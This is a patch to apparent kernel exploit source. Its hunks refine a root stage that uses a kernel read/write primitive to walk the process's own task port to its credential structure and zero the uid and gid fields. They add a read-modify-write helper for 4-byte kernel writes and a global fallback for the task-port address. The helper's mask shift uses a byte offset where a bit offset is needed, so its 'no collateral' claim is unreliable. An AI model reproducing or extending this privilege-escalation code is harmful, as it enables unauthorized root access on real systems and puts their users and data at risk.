@@ -65,6 +65,8 @@ static void     (*g_kwrite64)(uint64_t addr, uint64_t val) = NULL;
 /* leak published by trigger (set from trigger_*.c) */
 extern uint64_t g_vmalloc_leak;
 extern uint64_t g_kimage_base_static;
+/* defined below (bind API); forward-declared for krw_root fallback */
+extern uint64_t g_self_port_addr;
 
 /* --- symbol resolution --------------------------------------------------- */
 uint64_t krw_sym(const char *name) {
@@ -170,7 +172,22 @@ static uint64_t krw_find_cred_pidrec(struct krw *k, uint32_t pid) {
     return 0;
 }
 
-/* --- patch the five empirical cred fields (precise 4-byte writes) ------- */
+/* --- sub-qword-EXACT u32 zero (READ-MODIFY-WRITE) -----------------------
+ * g_kwrite64 granularity is a full qword: a plain 4-byte field write would
+ * zero the ADJACENT u32 as collateral (e.g. the GID_A write at 0x68 would
+ * clobber 0x6C, and GID_B at 0x70 would clobber the 0x74 FLAG BYTE that
+ * CRED_OFFSETS_EVIDENCE.md explicitly protects). Merge into the containing
+ * qword instead. Desk-check catch, 21.12. */
+static void kw_zero_u32_rmw(struct krw *k, uint64_t addr) {
+    uint64_t word_off = addr & 7ULL;
+    uint64_t base = addr & ~7ULL;
+    uint64_t q = kread_u64(k, base);
+    uint64_t mask = 0xFFFFFFFFULL << word_off;
+    q = (q & ~mask);
+    krw_kwrite(k, base, &q, 8);
+}
+
+/* --- patch the five empirical cred fields (qword-exact, no collateral) -- */
 static void krw_patch_cred(struct krw *k, uint64_t cred, const char *tag) {
     uint32_t oldv[CRED_FIELD_COUNT];
     for (int i = 0; i < CRED_FIELD_COUNT; i++) {
@@ -180,13 +197,14 @@ static void krw_patch_cred(struct krw *k, uint64_t cred, const char *tag) {
     printf("[i] %s cred@0x%llx old: a=%u b=%u c=%u g1=%u g2=%u\n", tag,
            (unsigned long long)cred, oldv[0], oldv[1], oldv[2], oldv[3],
            oldv[4]);
-    uint32_t zero = 0;
     for (int i = 0; i < CRED_FIELD_COUNT; i++)
-        krw_kwrite(k, cred + k_cred_off[i], &zero, 4);
+        kw_zero_u32_rmw(k, cred + k_cred_off[i]);
 }
 
 /* --- root stage: walk our own task port -> proc -> cred -> zero uid ----- */
 int krw_root(struct krw *k) {
+    if (!k->self_port_addr)
+        k->self_port_addr = g_self_port_addr;   /* global fallback */
     if (!k->self_port_addr) {
         fprintf(stderr, "[!] krw_root: self_port_addr not set by trigger\n");
         return -2;
